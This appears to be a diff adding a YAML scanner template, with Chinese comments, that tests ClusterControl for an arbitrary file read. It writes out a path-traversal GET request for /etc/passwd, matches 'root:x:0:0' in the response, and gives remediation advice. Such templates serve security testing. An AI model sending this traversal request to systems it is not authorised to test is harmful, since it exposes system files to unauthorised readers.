@@ -1,0 +1,46 @@
+Id:
+VulnIde: 'vuln-Tss-0674-2'
+Name: 'C17-1ClusterControl-任意文件读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/../../../../../../../../..//etc/passwd'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: 'root:x:0:0'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】C17-1ClusterControl-任意文件读取
+
+  漏洞复现：
+
+  payload：
+
+  GET /../../../../../../../../..//etc/passwd HTTP/1.1
+  Host: 
+  Accept-Encoding: identity
+  User-Agent: python-urllib3/1.26.4
+  【判定依据】响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-16776）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
